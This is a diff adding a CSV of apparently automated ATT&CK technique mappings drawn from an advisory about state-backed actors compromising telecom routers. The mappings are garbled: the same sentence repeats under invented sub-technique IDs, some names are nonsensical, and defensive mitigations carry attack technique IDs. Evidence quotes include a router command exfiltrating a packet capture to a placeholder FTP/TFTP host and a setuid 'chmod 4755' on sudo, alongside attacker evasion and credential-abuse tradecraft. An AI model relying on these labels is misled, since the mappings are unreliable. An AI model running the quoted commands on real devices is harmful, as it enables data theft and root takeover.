@@ -1,0 +1,264 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1210.001,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.002,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.003,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.004,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.005,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.006,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.007,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.008,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.009,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.010,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.011,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.012,Network Service Scanning,"These actors often modify routers to maintain persistent, long-term access to networks.",0,False,True
+T1210.001,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.002,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.003,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.004,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.005,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.006,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.007,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.008,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.009,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.010,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.011,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.012,Network Scanning,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,False,True
+T1210.001,Network Service Scanning,Monitor network services and tunnels,2,False,True
+T1211.001,Network Service Exploitation,,2,False,True
+T1212.001,Network Service Use,,2,False,True
+T1213.001,Network Service Monitoring,Monitor network services and tunnels,2,True,True
+T1214.001,Network Service Modification,,2,False,True
+T1215.001,Network Service Disablement,,2,False,True
+T1216.001,Network Service Reconfiguration,,2,True,True
+T1217.001,Network Service Exploitation,,2,False,True
+T1218.001,Network Service Use,,2,True,True
+T1219.001,Network Service Monitoring,Monitor network services and tunnels,2,True,True
+T1220.001,Network Service Disablement,,2,False,True
+T1221.001,Network Service Reconfiguration,,2,False,True
+T1210.001,Network Service Scanning,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1211.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1212.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1213.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,True,True
+T1214.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1215.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1216.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,True,True
+T1217.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1218.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,True,True
+T1219.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,True,True
+T1220.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1221.001,Network Service Scan,modifying router configurations for lateral movement pivoting between networks,3,False,True
+T1059.001,Exploiting a Vulnerability,Exploitation of zero-day vulnerabilities has not been observed to date.,4,True,True
+T1210.001,Creating a Sidelodged Process,,4,False,True
+T1210.002,Creating a Sidelodged Process,,4,False,True
+T1210.003,Creating a Sidelodged Process,,4,False,True
+T1210.004,Creating a Sidelodged Process,,4,False,True
+T1210.005,Creating a Sidelodged Process,,4,False,True
+T1210.006,Creating a Sidelodged Process,,4,False,True
+T1210.007,Creating a Sidelodged Process,,4,False,True
+T1210.008,Creating a Sidelodged Process,,4,False,True
+T1210.009,Creating a Sidelodged Process,,4,False,True
+T1210.010,Creating a Sidelodged Process,,4,False,True
+T1210.011,Creating a Sidelodged Process,,4,False,True
+T1210.001,Network Service Scanning,"The APT actors leverage infrastructure, such as virtual private servers (VPSs) and compromised intermediate routers , that have not been attributable to a publicly known botnet or obfuscation network infrastructure to target telecommunications and network service providers, including ISPs.",5,False,False
+T1210.002,Network Service Exploitation,"The APT actors leverage infrastructure, such as virtual private servers (VPSs) and compromised intermediate routers , that have not been attributable to a publicly known botnet or obfuscation network infrastructure to target telecommunications and network service providers, including ISPs.",5,False,False
+T1210.003,Network Service Reconnaissance,"The APT actors leverage infrastructure, such as virtual private servers (VPSs) and compromised intermediate routers , that have not been attributable to a publicly known botnet or obfuscation network infrastructure to target telecommunications and network service providers, including ISPs.",5,False,False
+T1210.004,Network Service Exploitation,The APT actors may target edge devices regardless of who owns a particular device.,5,False,True
+T1210.005,Network Service Reconnaissance,Devices owned by entities who do not align with the actors’ core targets of interest still present opportunities for use in attack pathways into targets of interest.,5,False,True
+T1210.006,Network Service Exploitation,"The actors leverage compromised devices and trusted connections or private interconnections (e.g., provider-to-provider or provider-to-customer links) to pivot into other networks.",5,False,False
+T1210.007,Network Service Reconnaissance,"In some instances, the actors modify routing and enable traffic mirroring (switch port analyzer (SPAN)/remote SPAN (RSPAN)/encapsulated remote SPAN (ERSPAN) where available) on compromised network devices and configure Generic Routing Encapsulation (GRE)/IPsec tunnels and static routes to achieve",5,False,True
+T1210.008,Network Service Exploitation,to achieve the same goal,5,False,True
+T1210.009,Network Service Reconnaissance,"Additionally, these APT actors often simultaneously exploit large numbers of vulnerable, Internet-exposed devices across many IP addresses and may revisit individual systems for follow-on operations.",5,False,True
+T1210.010,Network Service Exploitation,"Initial access vectors remain a critical information gap for parties working to understand the scope, scale, and impact of the actors’ malicious activity.",5,False,True
+T1210.011,Network Service Reconnaissance,The authoring agencies encourage organizations to provide compromise details to appropriate authorities (see Contact information) to continue improving all parties’ understanding and responses.,5,False,True
+T1210.012,Network Service Exploitation,"Notably, a number of these techniques can obfuscate the actors’ source IP address in system logs, as their actions may be recorded as originating from local IP addresses.",5,False,False
+T1059.001,Create Additional Lateral Movement Tools,The APT actors have been enabling SSH servers and opening external-facing ports on network devices to maintain encrypted remote access.,6,True,False
+T1210.001,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.002,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.003,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.004,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.005,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.006,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.007,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.008,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.009,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.010,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1210.011,Use Alternative Credentials,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,False,True
+T1059.001,Create Network Service,"Depending on the configuration of the Simple Network Management Protocol (SNMP) on the compromised network device, the APT actors enumerate and alter the configurations for other devices in the same community group, when possible .",7,True,True
+T1210.001,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.002,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.003,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.004,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.005,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.006,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.007,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.008,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.009,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.010,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.011,Create Network Service,"Where configuration changes were observed, they were issued as SNMP SET requests to writable objects from those hosts .",7,False,True
+T1210.001,Lateral Movement & Collection,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH.",8,False,True
+T1210.002,Lateral Movement & Collection,"From these devices, the APT actors passively collect TLP:CLEAR TLP:CLEAR U/OO/198904-25 | PP-25-3703 | September 2025 Ver. 1.1 11",8,False,True
+T1210.003,Lateral Movement & Collection,"To further support discovery and lateral movement, the APT actors may target: Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS)",8,False,False
+T1210.004,Lateral Movement & Collection,"This is achieved either from existing sources in the network (e.g., output of provider scripts) or through active survey of devices and Trivial File Transfer Protocol (TFTP), to include Multiprotocol Label Switching (MPLS) configuration information.",8,False,True
+T1210.005,Lateral Movement & Collection,"In-transit network traffic using native capabilities to capture or mirror traffic via the SPAN, RSPAN, or ERSPAN capabilities available on many router models.",8,False,True
+T1210.006,Lateral Movement & Collection,"Provider-held data, such as: Subscriber information, User content, Customer records",8,False,False
+T1059.001,Leveraging native PCAP functionalities,"Capturing network traffic containing credentials via compromised routers is a common method for further enabling lateral movement . This typically takes the form of: Leveraging native PCAP functionalities (e.g., Cisco’s Embedded Packet Capture) on routers to collect RADIUS or TACACS+ authentication ",9,True,False
+T1070.001,Brute forcing and re-using credentials,"Brute forcing and re-using credentials to access Cisco devices. If a router configuration is collected during initial exploitation and contains a weak hashed Cisco Type 5 (MD5) or 7 (legacy, weak reversible encoding) password .",9,False,True
+T1070.002,Brute forcing and re-using credentials,"Weak credentials, such as “cisco” as the username and password, are routinely exploited through these techniques.",9,False,True
+T1210.001,Scanning for open ports and services,"Scanning for open ports and services and mirroring (SPAN/RSPAN sessions), allowing traffic monitoring from multiple interfaces .",9,False,True
+T1210.002,Scanning for open ports and services,"Scanning for open ports and services and mirroring (SPAN/RSPAN sessions), allowing traffic monitoring from multiple interfaces .",9,False,True
+T1210.003,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.004,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.005,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.006,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.007,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.008,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1210.009,Running commands on the router,"Running commands on the router via SNMP, SSH, and HTTP GET or",9,False,True
+T1059.001,Create Child Process,"Many compromised devices use well known SNMP community strings, including “public” and “private”.",10,True,True
+T1070.001,Create Credential,"Many compromised devices use well known SNMP community strings, including “public” and “private”.",10,False,True
+T1210.001,Use Network Service,Configuring PCAP capabilities to collect network traffic.,10,False,True
+T1210.002,Use Network Service,Configuring tunnels.,10,False,True
+T1210.003,Use Network Service,Using monitoring tools present in the environment to monitor a device’s (commonly a router’s) configuration changes.,10,False,True
+T1210.004,Use Network Service,Updating routing tables to route traffic to actor-controlled infrastructure.,10,False,True
+T1210.005,Use Network Service,"Using several techniques to avoid detection of their activity, including: Disabling logging and/or disabling sending logs to central servers.",10,False,False
+T1210.006,Use Network Service,Stopping/starting event logging on network devices.,10,False,True
+T1210.007,Use Network Service,"Configuring a Cisco device to run a Guest Shell container to evade detection from collecting artifacts, data, or PCAP.",10,False,False
+T1001.001,Initiate Network Connection,"The APT actors leverage separate (potentially multiple) command and control channels for exfiltration to conceal their data theft within the noise of high- traffic nodes, such as proxies and Network Address Translation (NAT) pools.",10,True,True
+T1001.002,Initiate Network Connection,"The APT actors often use tunnels, such IPsec and GRE, to conduct C2 and exfiltration activities.",10,True,False
+T1001.003,Initiate Network Connection,"The APT actors abuse of peering connections (i.e., a direct interconnection between networks that allows traffic exchange without going through an intermediary)",10,True,False
+T1059.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1071.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1072.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1074.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1075.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1076.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1077.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1078.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1079.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1080.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1081.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap ftp://<domain/service>:*@<IP> Exfiltration copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1082.001,"Exfiltration over TCP ports other than 80, 443, 22, 3389, or",copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,False,True
+T1059.001,Enable Persistence,"The APT actors enabled sshd_operns, created a local user, and granted it sudo privileges (e.g., by editing /etc/sudoers or adding a file under /etc/sudoers.d/) to obtain root on the host OS after logging in via TCP/57722.",12,True,True
+T1210.001,Create a new user,The APT actors created a local user,12,False,False
+T1210.002,Grant elevated privileges,"The APT actors granted it sudo privileges (e.g., by editing /etc/sudoers or adding a file under /etc/sudoers.d/)",12,False,False
+T1210.003,Use sudo to execute commands,chmod 4755 /usr/bin/sudo,12,False,True
+T1059.001,Exfiltration Over HTTP,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1003.001,Data Exfiltration,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.001,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.002,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.003,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.004,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.005,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1071.006,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,False,True
+T1071.007,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,False,True
+T1071.008,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,False,True
+T1071.009,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,False,True
+T1071.010,Network Service Compromise,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,False,True
+T1059.001,Create Child Process,Hunt for actor-favored protocol patterns: · SSH on high non-default ports with 22x22/xxx22 numbering patterns from non-admin source IPs.,14,True,False
+T1070.001,Create Credential,,14,False,True
+T1071.001,Use Credential,,14,True,True
+T1072.001,Use Lateral Movement,,14,False,True
+T1074.001,Use Privilege Escalation,,14,True,True
+T1075.001,Use Privilege Escalation,,14,False,True
+T1076.001,Use Privilege Escalation,,14,False,True
+T1077.001,Use Privilege Escalation,,14,False,True
+T1078.001,Use Privilege Escalation,,14,True,True
+T1079.001,Use Privilege Escalation,,14,False,True
+T1080.001,Use Privilege Escalation,,14,False,True
+T1081.001,Use Privilege Escalation,,14,False,True
+T1059.001,Create Child Process,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,True,True
+T1070.001,Create Credential,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,False,True
+T1070.002,Use Credential,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files.",15,False,True
+T1071.001,Create Network Service,"Deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",15,True,True
+T1071.002,Use Network Service,"Deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",15,True,True
+T1072.001,Create Network Session,"Deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",15,False,True
+T1072.002,Use Network Session,"Deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",15,False,True
+T1073.001,Create Network Session,Inventory and continuously watch monitor session ... (SPAN/ERSPAN) and PCAP state.,15,False,True
+T1073.002,Use Network Session,Inventory and continuously watch monitor session ... (SPAN/ERSPAN) and PCAP state.,15,False,True
+T1074.001,Create Network Session,Inventory and continuously watch monitor session ... (SPAN/ERSPAN) and PCAP state.,15,True,True
+T1074.002,Use Network Session,Inventory and continuously watch monitor session ... (SPAN/ERSPAN) and PCAP state.,15,True,True
+T1075.001,Create Network Session,Inventory and continuously watch monitor session ... (SPAN/ERSPAN) and PCAP state.,15,False,True
+T1210.001,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.001,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1210.002,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.002,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1210.003,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.003,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1210.004,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.004,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1210.005,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.005,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1210.006,Network Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1071.006,Network Service Scanning,Indicators of compromise IP-based indicators The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,False,True
+T1210.001,Network Scanning,Table 5: cmd1 SFTP client File Name cmd1 MD5 Hash 33e692f435d6cf3c637ba54836c63373 SHA 256 Hash f2bbba1ea0f34b262f158ff31e00d39d89bbc471d04e8fca60a034cabe18e4f4 File Size (bytes) 3358720,17,False,True
+T1210.002,Network Scanning,"Table 6: new2 SFTP client File Name new2 SHA 256 Hash da692ea0b7f24e31696f8b4fe8a130dbbe3c7c15cea6bde24cccc1fb0a73ae9e File Type ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=294d1f19a085a730da19a",17,False,True
+T1059.001,Use of Privilege Escalation,content:,18,True,True
+T1059.001,Create alarms or alerts for unusual router administration,"Create alarms or alerts for unusual router administration access, commands, or other activity.",19,True,True
+T1059.002,Attempt to identify the full scope of a suspected compromise,Attempt to identify the full scope of a suspected compromise before mitigating.,19,True,True
+T1003,Disable outbound connections from management interfaces,Disable outbound connections from management interfaces to limit possible lateral movement activity between network devices [D3-OTF].,19,True,True
+T1004,Disable all unused ports and protocols,Disable all unused ports and protocols (both traffic and management protocols) [D3- ACH].,19,False,True
+T1005,Change all default administrative credentials,"Change all default administrative credentials, especially for network appliances and other network devices [D3-CFP].",19,True,True
+T1006,Require public-key authentication for administrative roles,Require public-key authentication for administrative roles. Disable password authentication where operationally feasible.,19,True,True
+T1007,Minimize authentication attempts and lockout windows,Minimize authentication attempts and lockout windows to slow brute force and sprayed attempts [D3-CH].,19,True,True
+T1008,Use the vendor recommended version of the network device,Use the vendor recommended version of the network device operating system and keep it updated with all patches.,19,True,True
+T1009,Upgrade unsupported network devices,Upgrade unsupported network devices to ones that are supported by the vendor with security updates [D3-SU].,19,False,True
+T1015,Implement management-plane isolation and control-plane,Implement management-plane isolation and control-plane policing (CoPP) [D3-NI].,19,False,True
+T1016,Place device management services in a dedicated network,"Place all device management services (SSH, HTTPS, SNMP, TACACS+/RADIUS, SCP/SFTP) strictly in a dedicated out-of-band management network or a",19,True,True
+T1059.001,Exfiltration Over HTTP,"Allow only approved management station IPs/subnets and jump servers. · Apply these restrictions to all SNMP, TACACS+/RADIUS (TCP/UDP 49/1812/1813), HTTPS (TCP/443 and any configured non-default port), SSH (TCP/22 and any configured non-default port), and SFTP/SCP.",20,True,False
+T1003.001,Lateral Movement via Network Shares,,20,True,True
+T1210.001,Lateral Movement via Network Shares,,20,False,True
+T1210.002,Lateral Movement via Network Shares,,20,False,True
+T1210.003,Lateral Movement via Network Shares,,20,False,True
+T1210.004,Lateral Movement via Network Shares,,20,False,True
+T1210.005,Lateral Movement via Network Shares,,20,False,True
+T1210.006,Lateral Movement via Network Shares,,20,False,True
+T1210.007,Lateral Movement via Network Shares,,20,False,True
+T1210.008,Lateral Movement via Network Shares,,20,False,True
+T1210.009,Lateral Movement via Network Shares,,20,False,True
+T1210.010,Lateral Movement via Network Shares,,20,False,True
+T1059.001,Use of strong cryptographic cipher suites,"Configure only strong cryptographic cipher suites for all management protocols (e.g., SSH, SFTP, HTTPS) and reject all weak ones.",21,True,True
+T1059.002,Enforce per-protocol rate limits,"Enforce per-protocol rate limits (particularly for SSH, HTTPS, SNMP, TACACS+/RADIUS) to blunt credential-guessing and slow “low-and-slow",21,True,True
+T1059.003,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.004,Enforce rate limits for Embedded Packet Capture,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.005,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.006,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.007,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.008,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.009,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.010,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.011,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.012,Enforce rate limits for tunnel setup,to blunt credential-guessing and slow “low-and-slow,21,True,True
+T1059.001,Create IKE policies consistent with applicable requirements,Create IKE policies consistent with applicable requirements and guidance on cryptographic algorithm use.,22,True,True
+T1059.002,Disable the Cisco Smart Install feature,Disable the Cisco Smart Install feature.,22,True,True
+T1059.003,Store credentials using strong cryptography,Store credentials using strong cryptography.,22,True,True
+T1059.004,Protect local credentials on Cisco networking devices using,Protect local credentials on Cisco networking devices using Type 8 (PBKDF2-SHA-256) where supported.,22,True,True
+T1059.005,Use Type 6 (AES) key encryption,"Use Type 6 (AES) key encryption to protect stored secrets (e.g., TACACS+/RADIUS shared secrets or IKE PSKs).",22,True,True
+T1059.006,Disable outbound connections from the VTYs,"Disable outbound connections from the VTYs (e.g., transport output none).",22,True,True
+T1059.007,Audit for unexpected enablement of IOS XR host SSH,Audit for unexpected enablement of IOS XR host SSH (sshd_operns) on TCP/57722.,22,True,True
+T1059.008,Disable the web configuration interface,"When not required, disable the web configuration interface on applicable Cisco networking devices by running no ip http server and no ip http secure-server.",22,True,False
+T1059.009,Enable only the HTTPS management interface,"If management via a web interface is required, ensure to enable only the HTTPS management interface by running the command ip http secure-server and keep no ip http server configured to prevent unencrypted access via HTTP.",22,True,True
+T1059.010,Add a final deny any any log line to all configured ACLs,Ensure a final deny any any log line is added to all configured ACLs.,22,True,True
+T1059.011,Disable Guest Shell,Disable Guest Shell where not operationally required.,22,True,True
+T1059.001,Disable or delete a guest shell,"For IOS XE, run guestshell disable to stop the container.",23,True,True
+T1059.002,Disable or delete a guest shell,"For NX-OS, run guestshell disable to stop the container.",23,True,True
+T1070.001,Restrict or disable access to a network service,Restrict (re)enabling Guest Shell.,23,False,True
+T1070.002,Restrict or disable access to a network service,"Enforce AAA command authorization (TACACS+/RADIUS) so only approved roles can run guestshell enable, guestshell run bash (IOS XE), run guestshell (NX-OS), guestshell disable/destroy, chvrf, dohost, or IOx-related commands.",23,False,True
+T1003.001,Monitor network traffic,"Forward container logs (e.g., journald/systemd inside Guest Shell) to your SIEM.",23,True,True
+T1003.002,Monitor network traffic,"Restrict egress to only required destinations (e.g., SIEM/AAA/telemetry collectors) with ACLs.",23,True,True
